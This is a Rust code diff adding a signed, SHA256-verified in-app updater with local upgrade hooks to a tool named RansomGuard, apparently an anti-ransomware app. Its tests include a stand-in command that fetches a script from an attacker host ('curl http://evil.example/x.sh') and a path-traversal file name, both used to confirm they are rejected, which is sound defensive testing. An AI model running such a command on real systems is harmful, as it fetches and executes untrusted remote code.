@@ -37,6 +37,10 @@ pub struct UpdateInfo {
     pub asset: Option<ReleaseAsset>,
     /// 是否强制升级（当前版本低于清单 min_version，或清单标记 required）
     pub required: bool,
+    /// 安装包 SHA256（仅签名清单下发，用于分块校验与断点续传）
+    pub sha256: String,
+    /// 是否来自验签清单：只有验签清单才允许应用内自动安装
+    pub signed: bool,
 }
 
 /// 签名升级清单中的单平台资产
@@ -245,21 +249,26 @@ pub fn sign_policy(private_key_b64: &str, json_text: &str) -> Result<String, Str
     Ok(format!("{POLICY_PREFIX}.{payload}.{sig}"))
 }
 
-fn policy_asset(policy: &Policy) -> Option<ReleaseAsset> {
+fn policy_asset(policy: &Policy) -> Option<(ReleaseAsset, String)> {
     let key = platform_key().to_ascii_lowercase();
     policy
         .assets
         .iter()
         .find(|a| a.platform.to_ascii_lowercase().contains(&key) && !a.url.is_empty())
-        .map(|a| ReleaseAsset {
-            name: a
-                .url
-                .rsplit('/')
-                .next()
-                .unwrap_or("RansomGuard.zip")
-                .to_string(),
-            url: a.url.clone(),
-            size: a.size,
+        .map(|a| {
+            (
+                ReleaseAsset {
+                    name: a
+                        .url
+                        .rsplit('/')
+                        .next()
+                        .unwrap_or("RansomGuard.zip")
+                        .to_string(),
+                    url: a.url.clone(),
+                    size: a.size,
+                },
+                a.sha256.trim().to_ascii_lowercase(),
+            )
         })
 }
 
@@ -351,6 +360,11 @@ pub fn evaluate(policy: &Policy, ctx: &CheckContext) -> CheckResult {
     let required = policy.required
         || (!policy.min_version.trim().is_empty()
             && is_newer(&policy.min_version, &ctx.current_version));
+    let picked = policy_asset(policy);
+    let (asset, sha256) = match picked {
+        Some((a, sha)) => (Some(a), sha),
+        None => (None, String::new()),
+    };
     CheckResult::Available(UpdateInfo {
         current: normalize_version(&ctx.current_version),
         latest,
@@ -365,8 +379,10 @@ pub fn evaluate(policy: &Policy, ctx: &CheckContext) -> CheckResult {
         } else {
             policy.page_url.clone()
         },
-        asset: policy_asset(policy),
+        asset,
         required,
+        sha256,
+        signed: policy.signed,
     })
 }
 
@@ -412,6 +428,9 @@ fn api_check(ctx: &CheckContext) -> Result<CheckResult, String> {
             .unwrap_or_else(|| RELEASES_PAGE.to_string()),
         asset: pick_asset(&assets, platform_key()),
         required: false,
+        // GitHub API 不提供逐资产校验值，只能跳转下载页手动安装
+        sha256: String::new(),
+        signed: false,
     }))
 }
 
@@ -440,6 +459,732 @@ pub fn open_releases_page(url: &str) -> Result<(), String> {
     #[cfg(not(any(target_os = "macos", target_os = "windows")))]
     let out = std::process::Command::new("xdg-open").arg(url).spawn();
     out.map(|_| ()).map_err(|e| format!("打开浏览器失败: {e}"))
+}
+
+// ===== 应用内平滑升级：断点续传 → SHA256 校验 → 前后 hook → 覆盖安装 =====
+
+/// 升级阶段（界面阶段条与文案共用）
+#[derive(Clone, Copy, Debug, PartialEq, Eq)]
+pub enum Phase {
+    Preparing,
+    Downloading,
+    Verifying,
+    PreHook,
+    Installing,
+    PostHook,
+    Done,
+    Failed,
+}
+
+impl Phase {
+    /// 阶段文案
+    pub fn label(self) -> &'static str {
+        match self {
+            Phase::Preparing => "准备升级",
+            Phase::Downloading => "下载安装包",
+            Phase::Verifying => "校验安装包",
+            Phase::PreHook => "执行升级前 hook",
+            Phase::Installing => "覆盖安装",
+            Phase::PostHook => "执行升级后 hook",
+            Phase::Done => "升级完成",
+            Phase::Failed => "升级失败",
+        }
+    }
+
+    /// 阶段条序号：0 下载 / 1 校验 / 2 安装 / 3 完成
+    pub fn step(self) -> usize {
+        match self {
+            Phase::Preparing | Phase::Downloading => 0,
+            Phase::Verifying => 1,
+            Phase::PreHook | Phase::Installing | Phase::PostHook => 2,
+            Phase::Done => 3,
+            Phase::Failed => 0,
+        }
+    }
+}
+
+/// 升级进度快照（后台线程写入，界面只读）
+#[derive(Clone, Debug, PartialEq, Eq)]
+pub struct Progress {
+    pub phase: Phase,
+    pub from_version: String,
+    pub to_version: String,
+    pub downloaded: u64,
+    pub total: u64,
+    /// 实时下载速度（字节/秒）
+    pub speed_bps: u64,
+    pub message: String,
+    /// 安装与 hook 全部完成，等待重启
+    pub done: bool,
+}
+
+impl Progress {
+    pub fn new(from_version: &str, to_version: &str) -> Self {
+        Self {
+            phase: Phase::Preparing,
+            from_version: normalize_version(from_version),
+            to_version: normalize_version(to_version),
+            downloaded: 0,
+            total: 0,
+            speed_bps: 0,
+            message: "准备升级".into(),
+            done: false,
+        }
+    }
+
+    /// 下载进度比例（0–1），未拿到总大小时为 0
+    pub fn fraction(&self) -> f32 {
+        if self.phase == Phase::Done {
+            return 1.0;
+        }
+        if self.total == 0 {
+            return 0.0;
+        }
+        (self.downloaded.min(self.total) as f32 / self.total as f32).clamp(0.0, 1.0)
+    }
+
+    /// 剩余秒数（速度未知时返回 0）
+    pub fn eta_secs(&self) -> u64 {
+        if self.speed_bps == 0 || self.total <= self.downloaded {
+            return 0;
+        }
+        (self.total - self.downloaded) / self.speed_bps
+    }
+}
+
+/// 升级可选项：只来自本地配置，签名清单无法下发 hook
+#[derive(Clone, Debug, Default, PartialEq, Eq)]
+pub struct UpgradeOptions {
+    pub pre_hook: String,
+    pub post_hook: String,
+}
+
+/// 下载缓存目录：安装包与断点分片都在这里，可随时安全清理
+pub fn download_dir() -> std::path::PathBuf {
+    crate::config::paths::config_dir().join("updates")
+}
+
+/// 清理下载缓存，返回释放的字节数
+pub fn clean_cache() -> u64 {
+    let mut freed = 0u64;
+    if let Ok(entries) = std::fs::read_dir(download_dir()) {
+        for entry in entries.flatten() {
+            let path = entry.path();
+            if path.is_file() {
+                freed += entry.metadata().map(|m| m.len()).unwrap_or(0);
+                let _ = std::fs::remove_file(&path);
+            }
+        }
+    }
+    freed
+}
+
+/// 是否为本平台的合法 SHA256（64 位十六进制）
+pub fn is_sha256_hex(s: &str) -> bool {
+    s.trim().len() == 64 && s.trim().chars().all(|c| c.is_ascii_hexdigit())
+}
+
+/// 当前平台是否支持应用内覆盖安装
+pub fn install_supported() -> bool {
+    cfg!(any(target_os = "macos", target_os = "windows"))
+}
+
+/// 是否允许应用内自动安装：必须来自验签清单且带 SHA256
+pub fn installable(info: &UpdateInfo) -> bool {
+    install_supported() && info.signed && info.asset.is_some() && is_sha256_hex(&info.sha256)
+}
+
+fn part_paths(dest: &std::path::Path) -> (std::path::PathBuf, std::path::PathBuf) {
+    let mut part = dest.as_os_str().to_os_string();
+    part.push(".part");
+    let mut meta = dest.as_os_str().to_os_string();
+    meta.push(".part.json");
+    (std::path::PathBuf::from(part), std::path::PathBuf::from(meta))
+}
+
+/// 分片可复用起始偏移：元数据不匹配或分片大于目标（已损坏）时从 0 重下
+fn resume_offset(meta_ok: bool, part_len: u64, expected: u64) -> u64 {
+    if !meta_ok {
+        return 0;
+    }
+    if expected > 0 {
+        if part_len > expected {
+            return 0;
+        }
+        if part_len == expected {
+            return expected;
+        }
+    }
+    part_len
+}
+
+/// 安装包文件名收敛：只保留安全字符，避免路径穿越
+fn safe_file_name(name: &str, version: &str) -> String {
+    let base = name.rsplit(['/', '\\']).next().unwrap_or(name).trim();
+    let cleaned: String = base
+        .chars()
+        .filter(|c| c.is_ascii_alphanumeric() || matches!(c, '-' | '_' | '.'))
+        .collect();
+    if cleaned.is_empty() || cleaned == "." || cleaned == ".." {
+        format!("RansomGuard-{}.zip", normalize_version(version))
+    } else {
+        cleaned
+    }
+}
+
+fn hex_digest(bytes: &[u8]) -> String {
+    bytes.iter().map(|b| format!("{b:02x}")).collect()
+}
+
+fn fmt_bytes(n: u64) -> String {
+    const UNITS: [&str; 4] = ["B", "KB", "MB", "GB"];
+    let mut v = n as f64;
+    let mut i = 0;
+    while v >= 1024.0 && i < UNITS.len() - 1 {
+        v /= 1024.0;
+        i += 1;
+    }
+    if i == 0 {
+        format!("{n} B")
+    } else {
+        format!("{v:.1} {}", UNITS[i])
+    }
+}
+
+fn tail(s: &str, max_chars: usize) -> String {
+    let chars: Vec<char> = s.chars().collect();
+    if chars.len() <= max_chars {
+        return s.trim().to_string();
+    }
+    chars[chars.len() - max_chars..]
+        .iter()
+        .collect::<String>()
+        .trim()
+        .to_string()
+}
+
+#[derive(Serialize, Deserialize)]
+struct PartMeta {
+    url: String,
+    sha256: String,
+}
+
+/// 断点续传下载安装包：边下边算 SHA256，完成后校验并落盘为正式文件
+///
+/// 分片与校验值绑定（URL / SHA256 变化即丢弃），校验失败会清理分片，避免坏缓存被反复复用
+pub fn download_asset(
+    url: &str,
+    dest: &std::path::Path,
+    sha256: &str,
+    size: u64,
+    base: &Progress,
+    on_progress: &mut dyn FnMut(Progress),
+) -> Result<u64, String> {
+    use std::cell::Cell;
+    use std::io::{Read, Seek, Write};
+    use std::time::Instant;
+
+    if url.trim().is_empty() {
+        return Err("安装包下载地址为空".into());
+    }
+    let expected = sha256.trim().to_ascii_lowercase();
+    if !is_sha256_hex(&expected) {
+        return Err("安装包缺少合法的 SHA256 校验值，已拒绝下载".into());
+    }
+    if let Some(dir) = dest.parent() {
+        std::fs::create_dir_all(dir).map_err(|e| format!("创建下载目录失败: {e}"))?;
+    }
+    let (part, meta_path) = part_paths(dest);
+    let meta_ok = std::fs::read_to_string(&meta_path)
+        .ok()
+        .and_then(|t| serde_json::from_str::<PartMeta>(&t).ok())
+        .map(|m| m.url == url.trim() && m.sha256 == expected)
+        .unwrap_or(false);
+    let part_len = std::fs::metadata(&part).map(|m| m.len()).unwrap_or(0);
+    let mut offset = resume_offset(meta_ok, part_len, size);
+    if offset == 0 && part.exists() {
+        let _ = std::fs::remove_file(&part);
+    }
+    let meta = PartMeta {
+        url: url.trim().to_string(),
+        sha256: expected.clone(),
+    };
+    let _ = std::fs::write(
+        &meta_path,
+        serde_json::to_vec(&meta).unwrap_or_default(),
+    );
+
+    let mut emit = |phase: Phase, downloaded: u64, total: u64, speed: u64, message: String| {        let mut p = base.clone();
+        p.phase = phase;
+        p.downloaded = downloaded;
+        p.total = total.max(downloaded);
+        p.speed_bps = speed;
+        p.message = message;
+        on_progress(p);
+    };
+
+    // 续传：先对已有分片做一次 SHA256，保证最终摘要覆盖全部字节
+    let mut hasher = Sha256::new();
+    if offset > 0 {
+        let mut f = std::fs::File::open(&part).map_err(|e| format!("读取断点分片失败: {e}"))?;
+        let mut buf = vec![0u8; 128 * 1024];
+        let mut read = 0u64;
+        loop {
+            let n = f
+                .read(&mut buf)
+                .map_err(|e| format!("读取断点分片失败: {e}"))?;
+            if n == 0 {
+                break;
+            }
+            hasher.update(&buf[..n]);
+            read += n as u64;
+        }
+        if read != offset {
+            offset = 0;
+            hasher = Sha256::new();
+            let _ = std::fs::remove_file(&part);
+        }
+        emit(
+            Phase::Downloading,
+            offset,
+            if size > 0 { size } else { 0 },
+            0,
+            format!("发现本地断点 {}，从断点续传", fmt_bytes(offset)),
+        );
+    }
+
+    let mut downloaded = offset;
+    let mut total = if size > 0 { size } else { 0 };
+    if offset < total || total == 0 {
+        let mut file = std::fs::OpenOptions::new()
+            .create(true)
+            .write(true)
+            .append(offset > 0)
+            .truncate(offset == 0)
+            .open(&part)
+            .map_err(|e| format!("创建分片文件失败: {e}"))?;
+        let range = format!("bytes={offset}-");
+        let headers: Vec<(&str, &str)> = if offset > 0 {
+            vec![("Range", range.as_str())]
+        } else {
+            Vec::new()
+        };
+        let status = Cell::new(0u16);
+        let total_cell = Cell::new(total);
+        let downloaded_cell = Cell::new(offset);
+        let speed_cell = Cell::new(0u64);
+        let mut window_start = Instant::now();
+        let mut window_bytes = offset;
+        let mut last_emit = Instant::now() - std::time::Duration::from_millis(150);
+        let mut restarted = false;
+        let mut write_err: Option<String> = None;
+        let resume_from = offset;
+        http::get_stream(
+            url.trim(),
+            &headers,
+            8 * 1024 * 1024 * 1024,
+            |s, len| {
+                status.set(s);
+                if size == 0 {
+                    match s {
+                        206 => total_cell.set(resume_from + len.unwrap_or(0)),
+                        200 => total_cell.set(len.unwrap_or(0)),
+                        _ => {}
+                    }
+                }
+            },
+            |chunk| {
+                let st = status.get();
+                if st != 200 && st != 206 {
+                    return false;
+                }
+                // 服务端忽略 Range：旧分片不能追加，直接截断重写整包
+                if st == 200 && resume_from > 0 && !restarted {
+                    restarted = true;
+                    let _ = file.set_len(0);
+                    let _ = file.seek(std::io::SeekFrom::Start(0));
+                    downloaded_cell.set(0);
+                    window_bytes = 0;
+                    window_start = Instant::now();
+                    hasher = Sha256::new();
+                }
+                if let Err(e) = file.write_all(chunk) {
+                    write_err = Some(format!("写入安装包失败: {e}"));
+                    return false;
+                }
+                hasher.update(chunk);
+                let now = Instant::now();
+                let done = downloaded_cell.get() + chunk.len() as u64;
+                downloaded_cell.set(done);
+                let elapsed = now.duration_since(window_start).as_secs_f64();
+                if elapsed >= 0.3 {
+                    let delta = done.saturating_sub(window_bytes);
+                    speed_cell.set((delta as f64 / elapsed) as u64);
+                    window_start = now;
+                    window_bytes = done;
+                }
+                if now.duration_since(last_emit) >= std::time::Duration::from_millis(120) {
+                    last_emit = now;
+                    let total_now = total_cell.get().max(done);
+                    emit(
+                        Phase::Downloading,
+                        done,
+                        total_now,
+                        speed_cell.get(),
+                        format!("已下载 {} / {}", fmt_bytes(done), fmt_bytes(total_now)),
+                    );
+                }
+                true
+            },
+        )?;
+        if let Some(e) = write_err {
+            return Err(e);
+        }
+        let st = status.get();
+        if st != 200 && st != 206 {
+            let _ = std::fs::remove_file(&part);
+            let _ = std::fs::remove_file(&meta_path);
+            return Err(format!("下载安装包失败：HTTP {st}"));
+        }
+        let _ = file.flush();
+        drop(file);
+        downloaded = std::fs::metadata(&part).map(|m| m.len()).unwrap_or(0);
+        total = total_cell.get();
+        if total > 0 && downloaded != total {
+            emit(
+                Phase::Downloading,
+                downloaded,
+                total,
+                0,
+                format!("下载不完整（{downloaded}/{total} 字节），已保留断点"),
+            );
+            return Err(format!(
+                "下载不完整（{downloaded}/{total} 字节），已保留断点，重试将自动续传"
+            ));
+        }
+    }
+
+    emit(
+        Phase::Verifying,
+        downloaded,
+        downloaded.max(total),
+        0,
+        "正在校验安装包 SHA256".into(),
+    );
+    let digest = hex_digest(&hasher.finalize());
+    if digest != expected {
+        // 分片可能被改坏或与服务端版本不一致，直接清理，下一次从头下载
+        let _ = std::fs::remove_file(&part);
+        let _ = std::fs::remove_file(&meta_path);
+        return Err(format!(
+            "安装包校验失败（期望 {expected}，实际 {digest}），已清理本地缓存分片"
+        ));
+    }
+    std::fs::rename(&part, dest).map_err(|e| format!("保存安装包失败: {e}"))?;
+    let _ = std::fs::remove_file(&meta_path);
+    Ok(downloaded)
+}
+
+/// 升级 hook 是否合法：必须是已存在的本地脚本绝对路径（不接受命令行与 URL）
+pub fn is_hook_script(path: &str) -> bool {
+    let p = std::path::Path::new(path.trim());
+    p.is_absolute() && p.is_file()
+}
+
+fn hook_command(path: &std::path::Path) -> std::process::Command {
+    use std::process::Command;
+    let ext = path
+        .extension()
+        .and_then(|e| e.to_str())
+        .unwrap_or("")
+        .to_ascii_lowercase();
+    #[cfg(target_os = "windows")]
+    {
+        if ext == "ps1" {
+            let mut c = Command::new("powershell");
+            c.args(["-NoProfile", "-ExecutionPolicy", "Bypass", "-File"])
+                .arg(path);
+            return c;
+        }
+        if ext == "cmd" || ext == "bat" {
+            let mut c = Command::new("cmd");
+            c.arg("/C").arg(path);
+            return c;
+        }
+    }
+    #[cfg(not(target_os = "windows"))]
+    {
+        if ext == "sh" || ext == "bash" || ext == "zsh" {
+            let shell = if ext == "zsh" { "zsh" } else { "bash" };
+            let mut c = Command::new(shell);
+            c.arg(path);
+            return c;
+        }
+    }
+    let _ = ext;
+    Command::new(path)
+}
+
+/// 执行升级 hook：注入 RG_* 环境变量，超时强制结束，失败返回退出码与输出尾部
+pub fn run_hook(
+    stage: &str,
+    hook: &str,
+    env: &[(&str, String)],
+    timeout: std::time::Duration,
+) -> Result<String, String> {
+    use std::process::Stdio;
+    let hook = hook.trim();
+    if hook.is_empty() {
+        return Ok(String::new());
+    }
+    if !is_hook_script(hook) {
+        return Err(format!(
+            "{stage} hook 必须是已存在的本地脚本绝对路径（不支持命令行与 URL）: {hook}"
+        ));
+    }
+    let mut cmd = hook_command(std::path::Path::new(hook));
+    cmd.env("RG_STAGE", stage);
+    for (k, v) in env {
+        cmd.env(k, v);
+    }
+    cmd.stdin(Stdio::null())
+        .stdout(Stdio::piped())
+        .stderr(Stdio::piped());
+    let mut child = cmd
+        .spawn()
+        .map_err(|e| format!("启动 {stage} hook 失败: {e}"))?;
+    let deadline = std::time::Instant::now() + timeout;
+    loop {
+        match child.try_wait() {
+            Ok(Some(_)) => break,
+            Ok(None) => {
+                if std::time::Instant::now() >= deadline {
+                    let _ = child.kill();
+                    let _ = child.wait();
+                    return Err(format!("{stage} hook 超时（{} 秒）已终止", timeout.as_secs()));
+                }
+                std::thread::sleep(std::time::Duration::from_millis(80));
+            }
+            Err(e) => return Err(format!("等待 {stage} hook 失败: {e}")),
+        }
+    }
+    let out = child
+        .wait_with_output()
+        .map_err(|e| format!("读取 {stage} hook 输出失败: {e}"))?;
+    let text = format!(
+        "{}{}",
+        String::from_utf8_lossy(&out.stdout),
+        String::from_utf8_lossy(&out.stderr)
+    );
+    let text = text.trim().to_string();
+    if !out.status.success() {
+        return Err(format!(
+            "{stage} hook 退出码 {:?}: {}",
+            out.status.code(),
+            tail(&text, 400)
+        ));
+    }
+    Ok(text)
+}
+
+fn find_file(dir: &std::path::Path, name: &str, depth: usize) -> Option<std::path::PathBuf> {
+    if depth == 0 {
+        return None;
+    }
+    let mut subdirs = Vec::new();
+    for entry in std::fs::read_dir(dir).ok()?.flatten() {
+        let path = entry.path();
+        if path.file_name().and_then(|n| n.to_str()) == Some(name) {
+            return Some(path);
+        }
+        if path.is_dir() {
+            subdirs.push(path);
+        }
+    }
+    subdirs
+        .into_iter()
+        .find_map(|d| find_file(&d, name, depth - 1))
+}
+
+#[cfg(target_os = "macos")]
+fn shell_quote(path: &std::path::Path) -> String {
+    let s = path.display().to_string();
+    format!("'{}'", s.replace('\'', "'\\''"))
+}
+
+#[cfg(target_os = "macos")]
+fn apple_escape(s: &str) -> String {
+    s.replace('\\', "\\\\").replace('"', "\\\"")
+}
+
+/// 解压安装包并请求管理员权限覆盖安装（macOS 走 install-macos.sh，Windows 走 install-windows.ps1）
+pub fn install_package(
+    zip: &std::path::Path,
+    on_progress: &mut dyn FnMut(Progress),
+    base: &Progress,
+) -> Result<String, String> {
+    use std::process::Command;
+    let mut p = base.clone();
+    p.phase = Phase::Installing;
+    p.message = "正在解压并请求管理员权限覆盖安装".into();
+    on_progress(p);
+    #[cfg(target_os = "macos")]
+    {
+        let dir = std::env::temp_dir().join(format!("ransom-guard-install-{}", std::process::id()));
+        let _ = std::fs::remove_dir_all(&dir);
+        std::fs::create_dir_all(&dir).map_err(|e| format!("创建临时目录失败: {e}"))?;
+        let st = Command::new("ditto")
+            .arg("-x")
+            .arg("-k")
+            .arg(zip)
+            .arg(&dir)
+            .status()
+            .map_err(|e| format!("解压安装包失败: {e}"))?;
+        if !st.success() {
+            return Err("解压安装包失败（ditto 退出异常）".into());
+        }
+        let script = find_file(&dir, "install-macos.sh", 3)
+            .ok_or("安装包内未找到 install-macos.sh，请打开下载页手动安装")?;
+        let cmdline = format!("bash {}", shell_quote(&script));
+        let script_src = format!(
+            "do shell script \"{}\" with administrator privileges",
+            apple_escape(&cmdline)
+        );
+        let out = Command::new("osascript")
+            .args(["-e", &script_src])
+            .output()
+            .map_err(|e| format!("请求管理员权限失败: {e}"))?;
+        if !out.status.success() {
+            return Err(format!(
+                "安装失败：{}",
+                tail(&String::from_utf8_lossy(&out.stderr), 300)
+            ));
+        }
+        Ok("已覆盖安装到 /Applications，后台守护将自动拉起".into())
+    }
+    #[cfg(target_os = "windows")]
+    {
+        let dir = std::env::temp_dir().join(format!("ransom-guard-install-{}", std::process::id()));
+        let _ = std::fs::remove_dir_all(&dir);
+        std::fs::create_dir_all(&dir).map_err(|e| format!("创建临时目录失败: {e}"))?;
+        let ps_quote = |p: &std::path::Path| p.display().to_string().replace('\'', "''");
+        let expand = format!(
+            "$ErrorActionPreference='Stop'; Expand-Archive -LiteralPath '{}' -DestinationPath '{}' -Force",
+            ps_quote(zip),
+            ps_quote(&dir)
+        );
+        let st = Command::new("powershell")
+            .args(["-NoProfile", "-ExecutionPolicy", "Bypass", "-Command", &expand])
+            .status()
+            .map_err(|e| format!("解压安装包失败: {e}"))?;
+        if !st.success() {
+            return Err("解压安装包失败（Expand-Archive 退出异常）".into());
+        }
+        let script = find_file(&dir, "install-windows.ps1", 3)
+            .ok_or("安装包内未找到 install-windows.ps1，请打开下载页手动安装")?;
+        let run = format!(
+            "Start-Process -FilePath powershell -Verb RunAs -Wait -ArgumentList @('-NoProfile','-ExecutionPolicy','Bypass','-File','{}')",
+            ps_quote(&script)
+        );
+        let out = Command::new("powershell")
+            .args(["-NoProfile", "-ExecutionPolicy", "Bypass", "-Command", &run])
+            .output()
+            .map_err(|e| format!("请求管理员权限失败: {e}"))?;
+        if !out.status.success() {
+            return Err(format!(
+                "安装失败：{}",
+                tail(&String::from_utf8_lossy(&out.stderr), 300)
+            ));
+        }
+        Ok("已覆盖安装到 Program Files\\RansomGuard".into())
+    }
+    #[cfg(not(any(target_os = "macos", target_os = "windows")))]
+    {
+        let _ = zip;
+        Err("当前平台暂不支持应用内自动安装，请打开下载页手动安装".into())
+    }
+}
+
+/// 重启自身（安装完成后拉起新版本）
+pub fn relaunch() {
+    if let Ok(exe) = std::env::current_exe() {
+        let _ = std::process::Command::new(exe).spawn();
+    }
+    std::process::exit(0);
+}
+
+/// 完整升级流程：断点续传 → 校验 → 升级前 hook → 覆盖安装 → 升级后 hook
+pub fn upgrade(
+    info: &UpdateInfo,
+    opts: &UpgradeOptions,
+    on_progress: &mut dyn FnMut(Progress),
+) -> Result<(), String> {
+    if !info.signed {
+        return Err("该更新未通过签名清单校验，只支持跳转下载页手动安装".into());
+    }
+    if !is_sha256_hex(&info.sha256) {
+        return Err("签名清单缺少 SHA256 校验值，已拒绝自动安装".into());
+    }
+    if !install_supported() {
+        return Err("当前平台暂不支持应用内自动安装，请打开下载页手动安装".into());
+    }
+    let asset = info.asset.clone().ok_or("当前平台没有可用的安装包")?;
+    let base = Progress::new(&info.current, &info.latest);
+    let dest = download_dir().join(safe_file_name(&asset.name, &info.latest));
+
+    // 校验失败通常意味着本地分片已损坏：清理后完整重下一次
+    let mut attempt = 0;
+    loop {
+        attempt += 1;
+        match download_asset(&asset.url, &dest, &info.sha256, asset.size, &base, on_progress) {
+            Ok(_) => break,
+            Err(e) if attempt == 1 && e.contains("校验失败") => {
+                let _ = std::fs::remove_file(&dest);
+                continue;
+            }
+            Err(e) => return Err(e),
+        }
+    }
+
+    let mut env: Vec<(&str, String)> = vec![
+        ("RG_FROM", info.current.clone()),
+        ("RG_TO", info.latest.clone()),
+        ("RG_ASSET", dest.display().to_string()),
+        ("RG_PLATFORM", platform_key().to_string()),
+    ];
+    if !opts.pre_hook.trim().is_empty() {
+        let mut p = base.clone();
+        p.phase = Phase::PreHook;
+        p.message = "执行升级前 hook（可用于备份数据、停止业务）".into();
+        on_progress(p);
+        run_hook("pre", &opts.pre_hook, &env, std::time::Duration::from_secs(300))?;
+    }
+
+    let installed = install_package(&dest, on_progress, &base)?;
+
+    let mut note = String::new();
+    if !opts.post_hook.trim().is_empty() {
+        let mut p = base.clone();
+        p.phase = Phase::PostHook;
+        p.message = "执行升级后 hook（可用于迁移配置、验证服务）".into();
+        on_progress(p);
+        env.push(("RG_INSTALLED", "1".to_string()));
+        // 安装已生效，后置 hook 失败只提示不回滚
+        if let Err(e) = run_hook("post", &opts.post_hook, &env, std::time::Duration::from_secs(300)) {
+            note = e;
+        }
+    }
+
+    let mut p = base.clone();
+    p.phase = Phase::Done;
+    p.done = true;
+    p.message = if note.is_empty() {
+        format!("{installed}，重启后即用新版本")
+    } else {
+        format!("{installed}；升级后 hook 提示：{note}")
+    };
+    on_progress(p);
+    Ok(())
 }
 
 #[cfg(test)]
@@ -616,5 +1361,103 @@ mod tests {
             assert!(parsed.is_err(), "发布构建必须拒绝未签名清单");
         }
         assert!(parse_policy("RGUP1.bad").is_err());
+    }
+
+    #[test]
+    fn resume_offset_only_reuses_trusted_partial() {
+        assert_eq!(resume_offset(false, 100, 1000), 0, "元数据不匹配必须重下");
+        assert_eq!(resume_offset(true, 0, 1000), 0);
+        assert_eq!(resume_offset(true, 100, 1000), 100);
+        assert_eq!(resume_offset(true, 1000, 1000), 1000);
+        assert_eq!(resume_offset(true, 1001, 1000), 0, "分片大于目标视为损坏");
+        assert_eq!(resume_offset(true, 123, 0), 123);
+    }
+
+    #[test]
+    fn sha256_hex_and_safe_file_name() {
+        assert!(is_sha256_hex(&"a".repeat(64)));
+        assert!(!is_sha256_hex(&"g".repeat(64)));
+        assert!(!is_sha256_hex("abc"));
+        assert_eq!(
+            safe_file_name("RansomGuard-0.3.0-macOS-arm64.zip", "0.3.0"),
+            "RansomGuard-0.3.0-macOS-arm64.zip"
+        );
+        assert_eq!(safe_file_name("../../evil.zip", "0.3.0"), "evil.zip");
+        assert_eq!(safe_file_name("", "v0.3.0"), "RansomGuard-0.3.0.zip");
+    }
+
+    #[test]
+    fn progress_fraction_and_eta() {
+        let mut p = Progress::new("v0.2.0", "0.3.0");
+        assert_eq!(p.from_version, "0.2.0");
+        assert_eq!(p.to_version, "0.3.0");
+        assert_eq!(p.fraction(), 0.0);
+        p.total = 1000;
+        p.downloaded = 250;
+        assert!((p.fraction() - 0.25).abs() < 1e-6);
+        p.speed_bps = 100;
+        assert_eq!(p.eta_secs(), 7);
+        p.phase = Phase::Done;
+        assert_eq!(p.fraction(), 1.0);
+        assert_eq!(Phase::PostHook.step(), 2);
+        assert_eq!(Phase::Downloading.step(), 0);
+    }
+
+    #[test]
+    fn installable_requires_signed_policy_and_sha256() {
+        let mut info = UpdateInfo {
+            current: "0.2.0".into(),
+            latest: "0.3.0".into(),
+            published_at: String::new(),
+            notes: String::new(),
+            page_url: RELEASES_PAGE.into(),
+            asset: Some(ReleaseAsset {
+                name: "RansomGuard-0.3.0-macOS-arm64.zip".into(),
+                url: "https://example.com/a.zip".into(),
+                size: 1024,
+            }),
+            required: false,
+            sha256: String::new(),
+            signed: false,
+        };
+        assert!(!installable(&info), "未验签清单不允许应用内安装");
+        info.signed = true;
+        assert!(!installable(&info), "缺少 SHA256 不允许安装");
+        info.sha256 = "b".repeat(64);
+        assert_eq!(installable(&info), install_supported());
+    }
+
+    #[test]
+    fn hook_rejects_non_local_paths() {
+        assert!(!is_hook_script("curl http://evil.example/x.sh"));
+        assert!(!is_hook_script("relative/hook.sh"));
+        assert!(!is_hook_script("/no/such/rg-hook.sh"));
+    }
+
+    #[cfg(unix)]
+    #[test]
+    fn hook_runs_with_stage_env_and_reports_failure() {
+        let path = std::env::temp_dir().join(format!("rg-hook-{}.sh", std::process::id()));
+        std::fs::write(&path, "#!/bin/sh\necho \"$RG_STAGE:$RG_FROM\"\n").unwrap();
+        assert!(is_hook_script(path.to_str().unwrap()));
+        let out = run_hook(
+            "pre",
+            path.to_str().unwrap(),
+            &[("RG_FROM", "0.2.0".into())],
+            std::time::Duration::from_secs(20),
+        )
+        .unwrap();
+        assert!(out.contains("pre:0.2.0"), "hook 应拿到注入的环境变量: {out}");
+
+        std::fs::write(&path, "#!/bin/sh\nexit 3\n").unwrap();
+        let err = run_hook(
+            "post",
+            path.to_str().unwrap(),
+            &[],
+            std::time::Duration::from_secs(20),
+        )
+        .unwrap_err();
+        assert!(err.contains("退出码"), "失败要带回退出码: {err}");
+        let _ = std::fs::remove_file(&path);
     }
 }
